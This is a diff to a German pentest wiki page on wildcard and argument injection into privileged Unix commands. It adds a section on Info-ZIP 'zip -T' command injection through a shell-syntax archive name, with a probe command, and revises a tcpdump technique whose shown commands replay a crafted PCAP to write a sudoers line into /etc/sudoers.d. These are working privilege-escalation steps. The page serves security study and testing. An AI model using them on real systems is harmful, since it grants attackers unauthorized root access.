@@ -2,9 +2,11 @@
 
 {{#include ../../banners/hacktricks-training.md}}
 
-> Eine **Argumentinjektion** durch Platzhalter (auch *Glob* genannt) tritt auf, wenn ein privilegiertes Skript ein Unix-Binary wie `tar`, `chown`, `rsync`, `zip`, `7z`, … mit einem nicht in Anführungszeichen gesetzten Platzhalter wie `*` ausführt.  
-> Da die Shell den Platzhalter **vor** der Ausführung des Binaries expandiert, kann ein Angreifer, der Dateien im Arbeitsverzeichnis anlegen kann, Dateinamen erstellen, die mit `-` beginnen, sodass sie als **Optionen statt als Daten** interpretiert werden, und so beliebige Flags oder sogar Befehle einschleusen.<sup>[[6]](#references)</sup>
-> Diese Seite fasst die nützlichsten Primitiven, aktuelle Forschung und moderne Erkennungsmethoden für 2023–2025 zusammen.
+> Wildcard-Injection (auch *Glob* genannt) **Argumentinjektion** tritt auf, wenn ein privilegiertes Skript ein Unix-Programm wie `tar`, `chown`, `rsync`, `zip`, `7z`, … mit einem nicht in Anführungszeichen gesetzten Platzhalter wie `*` ausführt.  
+> Da die Shell den Platzhalter **vor** der Ausführung des Programms expandiert, kann ein Angreifer, der Dateien im Arbeitsverzeichnis erstellen kann, Dateinamen mit einem vorangestellten `-` erzeugen, sodass sie als **Optionen statt als Daten** interpretiert werden, und so beliebige Flags oder sogar Befehle einschleusen.<sup>[[6]](#references)</sup>
+> Diese Seite stellt nützliche Techniken und aktuelle Forschungsergebnisse bis 2026 zusammen.
+
+Informationen zur Suche nach privilegierten Jobs finden Sie unter [Cron und systemd-Timer](../processes-crontab-systemd-dbus/cron-and-systemd-timers.md). Informationen zu rsync-spezifischen Daemon-Angriffsflächen finden Sie unter [Penetrationstests für rsync](../../network-services-pentesting/873-pentesting-rsync.md).
 
 ## <span class="translation-source-anchor" id="chown--chmod"></span>Besitzer ändern / Zugriffsrechte ändern
 
@@ -107,7 +109,24 @@ Das funktioniert auch mit `-- *`, da die 7-Zip-Befehlszeile ausdrücklich sowohl
 
 ## zip
 
-Wenn eine Anwendung benutzergesteuerte Dateinamen an `zip` übergibt (entweder über einen Platzhalter oder indem Namen ohne `--` aufgelistet werden), gibt es zwei sehr praktische Angriffsmöglichkeiten.<sup>[[2]](#references)[[3]](#references)</sup>
+### <span class="translation-source-anchor" id="archive-name-injection-in-info-zip-zip--t"></span>Archivnamen-Injection in Info-ZIP `zip -T`
+
+Eine separate Angriffsfläche entsteht, wenn ein privilegierter Wrapper **ein Archiv mit einem vom Angreifer gewählten Namen testet** und dazu `zip -T` verwendet – selbst wenn der Wrapper den Namen als ein einziges, in Anführungszeichen gesetztes Argument übergibt und `*` niemals expandiert. Betroffene Unix-Versionen von Info-ZIP interpolieren den Archivpfad in den Befehl, mit dem das Testprogramm aufgerufen wird. Shell-Metazeichen im **Dateinamen** des Archivs – nicht in einem Archiveintrag und auch nicht in einer injizierten `-TT`-Option – können dann mit der Identität des Wrappers ausgeführt werden.<sup>[[19]](#references)[[20]](#references)</sup>
+
+Prüfen Sie den Patch-Status des installierten Pakets: Debian hat dies in `zip` 3.0-16 behoben, und Hersteller-Backports können eine andere Versionsnummer haben. Der `zip`-Build von macOS war vom ursprünglichen Bericht nicht betroffen.<sup>[[19]](#references)[[21]](#references)</sup>
+
+In einem temporären Testverzeichnis auf einem betroffenen Build erstellt diese harmlose Probe ein Archiv, dessen Dateiname wörtlich Shell-Syntax enthält, und lässt es anschließend mit `zip -T` testen. Die Markierungsdatei zeigt, dass der Testbefehl von einer Shell interpretiert wurde; dazu ist **keine** Kontrolle über den Inhalt des Archivs erforderlich, abgesehen davon, ein gültiges Archiv zu erstellen.<sup>[[19]](#references)[[20]](#references)</sup>
+
+```bash
+printf 'test\n' > input.txt
+zip "';id >marker;'.zip" input.txt
+zip -T "';id >marker;'.zip"
+cat marker
+```
+
+### <span class="translation-source-anchor" id="option-looking-member-filenames"></span>Mit Optionen verwechselbare Mitgliedsdateinamen
+
+Zwei weitere praktische Grundformen existieren, wenn eine Anwendung benutzergesteuerte Dateinamen an `zip` übergibt (entweder über einen Platzhalter oder indem sie Namen ohne `--` aufzählt). Dafür müssen die als *Mitglieder* übergebenen Argumente kontrolliert werden, nicht der Archivpfad.<sup>[[2]](#references)[[3]](#references)</sup>
 
 - RCE über Test-Hook: Mit `-T` wird „Archiv testen“ aktiviert, und `-TT <cmd>` ersetzt das Testprogramm durch ein beliebiges Programm (Langform: `--unzip-command <cmd>`). Wenn sich Dateinamen mit vorangestelltem `-` einschleusen lassen, verteile die Optionen auf mehrere Dateinamen, damit die Kurzoptionsauswertung funktioniert.<sup>[[2]](#references)[[3]](#references)</sup>
 
@@ -260,10 +279,10 @@ sudo tcpdump -c10 -w/var/cache/captures/a/ -Z root \
   -F /var/cache/captures/filter.aaaaaaaa-aaaa-aaaa-aaaa-aaaaaaaaaaaa
 ```
 
-- Beliebige Inhalte schreiben, indem ein präparierter PCAP über `-r` wiedergegeben wird (z. B. um eine sudoers-Zeile hinzuzufügen).<sup>[[3]](#references)[[18]](#references)</sup>
+- PCAP-strukturiertes Schreiben durch erneutes Abspielen einer präparierten Aufzeichnung mit `-r`. Die Ausgabe von `-w` enthält binäre PCAP-Header und eignet sich daher **nicht** für beliebige Schreibvorgänge mit exakt vorgegebenen Bytes. Ein textbasierter Verbraucher wie sudoers akzeptiert möglicherweise trotzdem eine spätere Payload-Zeile, obwohl er den Header als ungültige Syntax zurückweist; überprüfen Sie dieses Verhalten des Verbrauchers, bevor Sie sich auf den Schreibvorgang verlassen.<sup>[[3]](#references)[[18]](#references)</sup>
 
 <details>
-<summary>Eine PCAP-Datei erstellen, die die exakte ASCII-Payload enthält, und sie als Root schreiben</summary>
+<summary>Eine PCAP-Datei mit einer eingebetteten sudoers-Zeile erneut abspielen</summary>
 
 ```bash
 # On attacker box: craft a UDP packet stream that carries the target line
@@ -275,6 +294,7 @@ cat sudoers | nc -u 127.0.0.1 9001; kill %1
 sudo tcpdump -c10 -w/var/cache/captures/a/ -Z root \
   -r sudoers.pcap -w /etc/sudoers.d/1111-aaaa \
   -F /var/cache/captures/filter.aaaaaaaa-aaaa-aaaa-aaaa-aaaaaaaaaaaa
+# The output begins with PCAP bytes; validate the target parser before using it.
 ```
 
 </details>
@@ -288,6 +308,8 @@ sudo tcpdump -c10 -w/var/cache/captures/a/ -V /root/root.txt \
 ```
 
 ---
+
+
 
 ## <span class="translation-source-anchor" id="references"></span>Quellen
 
@@ -309,5 +331,7 @@ sudo tcpdump -c10 -w/var/cache/captures/a/ -V /root/root.txt \
 - [16] [Git configuration documentation](https://git-scm.com/docs/git-config)
 - [17] [OpenBSD-`scp`-Handbuch](https://man.openbsd.org/scp)
 - [18] [tcpdump(8)-Handbuch](https://man7.org/linux/man-pages/man8/tcpdump.8.html)
-
+- [19] [Harry Sintonen – Info-ZIP: Befehlsinjektion über die Testoption](https://sintonen.fi/advisories/infozip-test-option-command-injection.txt)
+- [20] [oss-security – Offenlegung einer Befehlsinjektion über die Testoption von Info-ZIP](https://www.openwall.com/lists/oss-security/2026/08/14/1)
+- [21] [Debian – Behebung einer Befehlsinjektion in Info-ZIP](https://sources.debian.org/data/main/z/zip/3.0-16/debian/patches/fix-command-injection.patch)
 {{#include ../../banners/hacktricks-training.md}}
